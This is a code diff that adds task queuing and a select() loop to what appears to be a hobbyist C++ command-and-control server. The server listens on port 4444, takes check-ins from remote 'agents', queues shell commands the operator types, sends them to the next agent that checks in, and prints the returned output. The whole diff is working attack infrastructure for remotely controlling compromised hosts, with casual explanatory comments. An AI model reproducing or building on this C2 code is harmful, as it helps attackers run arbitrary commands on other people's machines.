@@ -8,6 +8,7 @@
     #include <sys/socket.h>
     #include <arpa/inet.h>
     #include <unistd.h>
+    #include <sys/select.h>
 #endif
 
 #include <cstdio>
@@ -16,6 +17,13 @@
 
 
 static const uint16_t LISTEN_PORT = 4444;
+
+//--Pending_task--------------------------------------------
+//Holds the next command to send to the agent
+//Empty string = nothing queued = send NOOP
+//Max of 512 bytes - enough for any shell command
+
+static char pending_task[512] = {0};
 
 //platform_int()---------------------------------------------
 bool platform_init(){
@@ -66,14 +74,49 @@ void handle_client(socket_t client, const char* client_ip){
         //It is NOT Null terminated \0 - we print exactly len bytes
         printf("[+] CHECKIN from %s - hostname: %.*s\n", client_ip, (int)len, (char*)buf); //so basically the useless gibberish you see %.*s means something useful 
         //what it does it make sure that when the program is printing the hostname it doesn't print all those extra garbage in your ram :) trash analogy i know
-
-        //send NOOP - no payload, jsut the 5 byte Header
-        if (!send_frame(client, MsgType::NOOP, nullptr, 0))
+        delete [] buf;
+        buf = nullptr;
+        if (pending_task[0] != '\0')
         {
-            printf("[!] failed to send NOOP\n");
+            //we have a task - send it
+            uint32_t task_len = (uint32_t)strlen(pending_task);
+            printf("[*] Sending task: %s\n", pending_task);
+
+            if (!send_frame(client, MsgType::TASK, pending_task, task_len))
+            {
+                printf("[!]Failed to send task\n");
+                platform_close_socket(client);
+                return;
+            }
+            //wait for result
+            MsgType result_type;
+            uint8_t* result_buf = nullptr;
+            uint32_t result_len = 0;
+
+            if (!recv_frame(client, result_type,result_buf,result_len))
+            {
+                printf("[!] Failed to receive RESULT\n");
+                platform_close_socket(client);
+                return;
+            }
+            if (result_type  == MsgType::RESULT)
+            {
+                printf("[*] Result: \n%.*s\n", (int)result_len, (char*)result_buf);
+            }
+            delete[]result_buf;
+            memset(pending_task, 0, sizeof(pending_task));
+            
         }else
         {
-            printf("[+] NOOP sent\n");
+            //No task - send NOOP
+            if (!send_frame(client, MsgType::NOOP, nullptr, 0))
+            {
+                printf("[!]Failed to send NOOP \n");
+            }else
+            {
+                printf("[+] NOOP sent \n");
+            }
+            
         }
         break;
     case MsgType::TASK:
@@ -94,7 +137,7 @@ void handle_client(socket_t client, const char* client_ip){
 //sorry for all this demarcations it's good for code readability
 //main-----------------------------------------------
 int main(){
-    if (!platform_init()) return 1;
+    if (!platform_init()) return 1; //doing this does absolutely nothing you can write the if/else statement in another way if you feel like
 
     //create a listening socket
     socket_t listener = socket(AF_INET, SOCK_STREAM, 0);
@@ -138,35 +181,93 @@ int main(){
     printf("[*] Server listening on port %d\n", LISTEN_PORT);
 
     //Accept loop - runs forever, handles one Agent at a time
+    //main select loop
 
     while (true)
     {
-        struct sockaddr_in client_addr;
-        socklen_t client_len = sizeof(client_addr);
+       //rebuild the fd_set every iteration - select() modifies it in place
+       fd_set readfds;
+       FD_ZERO(&readfds); // 
+       FD_SET(listener, &readfds); //watch for agent connections
 
-        //the accept() blocks here until an agent connects
-        //returns a NEW socket just for the client - listener stays open
+    #ifndef _WIN32
+        FD_SET(STDIN_FILENO, &readfds); //watch for operator output
+        //STDIN_FILENO = 0 (the keyboard)
+        //wow so windows being windows does not allow select() to work reliably 
+        
+        int nfds = listener + 1; //select() needs highest fd + 1;
+    #endif
+        //Timeout:wake up every 5 seconds even if nothing happens
+        //without timeout, select() blocks forever if no agent connects
 
-        socket_t client = accept(listener, (struct sockaddr*)&client_addr, &client_len);
+        struct timeval tv;
+        tv.tv_sec = 5;
+        tv.tv_usec = 0;
+    
+    #ifdef _WIN32
+        int ready = select((int)listener + 1, &readfds, nullptr, nullptr, &tv);
+    #else 
+        int ready = select(nfds, &readfds, nullptr, nullptr, &tv);
+    #endif
+        
+        if(ready < 0){
+            printf("[!] select() error\n");
+            break;
+        }
 
-        if (client == INVALID_SOCK)
+        if(ready == 0){
+            //Timeout -- Nothing happened, loop again
+            //Good place to print the heartbeat
+            printf("[!] Heartbeat timed out..... Waiting..");
+            continue;
+        }
+
+    //---------check if the operator typed a command---------------------------------------
+    #ifndef _WIN32
+        if (FD_ISSET(STDIN_FILENO, &readfds))
         {
-            printf("[!] accept() failed\n");
-            continue; //don't die - keep listening
+            //fgets reads one line from stdin including newline
+            char input[512] = {0};
+            if (fgets(input , sizeof(input), stdin))
+            {
+                //Strip the trailing newline fgets leaves in
+                //strcspn returns the index of the first \n or \r
+
+                // Strip ALL trailing whitespace — newlines, carriage returns, spaces
+            size_t end = strlen(input);
+            while (end > 0 && (input[end-1] == '\n' || input[end-1] == '\r' || input[end-1] == ' ')) {
+            input[--end] = '\0';
+            }    
+            }
+            if (input[0] != '\0') 
+                {
+                    strncpy(pending_task,input, sizeof(pending_task) - 1);
+                    printf("[*] Task queued: \"%s\"\n", pending_task);
+                    printf("[*] Waiting for agent to check in.....\n");
+                }
+                
+            
+        }
+    #endif
+        //--Check if an agent is connecting----------------------
+        if(FD_ISSET(listener, &readfds)){
+            struct sockaddr_in client_addr;
+            socklen_t client_len = sizeof(client_addr);
+
+            socket_t client = accept(listener, (struct sockaddr*)&client_addr, &client_len);
+            if (client == INVALID_SOCK)
+            {
+                printf("[!] accept() failed\n");
+                continue;
+            }
+            char client_ip[INET_ADDRSTRLEN];
+            inet_ntop(AF_INET, &client_addr.sin_addr, client_ip, sizeof(client_ip));
+
+            handle_client(client, client_ip);
 
         }
         
-        //convert the client's IP from binary to string
-        char client_ip[INET_ADDRSTRLEN];
-        inet_ntop(AF_INET, &client_addr.sin_addr, client_ip, sizeof(client_ip));
-
-        handle_client(client, client_ip);
-        //After handle_client() returns, loop back and wait for the next agent
     }
-    
     platform_close_socket(listener);
     return 0;
-
-    //You may think ohh wait he just copied AI but i can explain every ounce of this code soo... if you have a question just hit me up
-
 }
